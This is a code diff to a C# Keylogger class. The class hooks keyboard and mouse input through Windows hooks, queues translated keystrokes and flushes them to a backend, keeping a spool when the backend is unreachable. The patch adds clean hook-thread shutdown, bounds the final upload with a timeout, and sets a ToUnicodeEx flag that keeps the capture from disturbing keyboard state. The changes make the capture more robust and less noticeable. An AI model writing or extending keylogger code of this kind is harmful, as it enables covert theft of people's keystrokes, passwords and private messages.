@@ -145,6 +145,7 @@ public sealed class Keylogger : IDisposable
     // translates the key and queues it; a dedicated STA thread does the rest.
     private readonly BlockingCollection<KeyEvent> _keyQueue = new(new ConcurrentQueue<KeyEvent>(), 4096);
     private Thread? _hookThread;
+    private uint _hookThreadId;
     private Thread? _processorThread;
     private IntPtr _hookHandle = IntPtr.Zero;
     private IntPtr _mouseHookHandle = IntPtr.Zero;
@@ -253,6 +254,7 @@ public sealed class Keylogger : IDisposable
 
     private void HookThreadMain()
     {
+        _hookThreadId = GetCurrentThreadId();
         using var process = Process.GetCurrentProcess();
         using var module = process.MainModule!;
         var moduleHandle = GetModuleHandle(module.ModuleName);
@@ -293,6 +295,12 @@ public sealed class Keylogger : IDisposable
 
     [DllImport("user32.dll")]
     private static extern bool GetMessage(out Msg lpMsg, IntPtr hWnd, uint wMsgFilterMin, uint wMsgFilterMax);
+
+    [DllImport("user32.dll", SetLastError = true)]
+    private static extern bool PostThreadMessage(uint idThread, uint msg, IntPtr wParam, IntPtr lParam);
+
+    [DllImport("kernel32.dll")]
+    private static extern uint GetCurrentThreadId();
 
     [DllImport("user32.dll")]
     private static extern bool TranslateMessage(ref Msg lpMsg);
@@ -1541,7 +1549,7 @@ public sealed class Keylogger : IDisposable
         }
 
         var builder = new StringBuilder(8);
-        var mapped = ToUnicodeEx(vk, MapVirtualKey(vk, 0), keyboardState, builder, builder.Capacity, 0, _keyboardLayout);
+        var mapped = ToUnicodeEx(vk, MapVirtualKey(vk, 0), keyboardState, builder, builder.Capacity, 0x00000004, _keyboardLayout);
         if (mapped > 0)
             return builder.ToString();
 
@@ -1656,14 +1664,18 @@ public sealed class Keylogger : IDisposable
             UnhookWindowsHookEx(_mouseHookHandle);
             _mouseHookHandle = IntPtr.Zero;
         }
+        if (_hookThreadId != 0)
+            PostThreadMessage(_hookThreadId, 0x0012 /* WM_QUIT */, IntPtr.Zero, IntPtr.Zero);
+        try { _hookThread?.Join(TimeSpan.FromSeconds(1)); } catch { }
 
         try
         {
-            FlushLockedAsync().GetAwaiter().GetResult();
+            var flush = Task.Run(FlushLockedAsync);
+            flush.Wait(TimeSpan.FromSeconds(2));
         }
         catch
         {
-            // Best effort final flush.
+            // Best effort final flush; the spool persists if the backend is unreachable.
         }
 
         _keyQueue.Dispose();
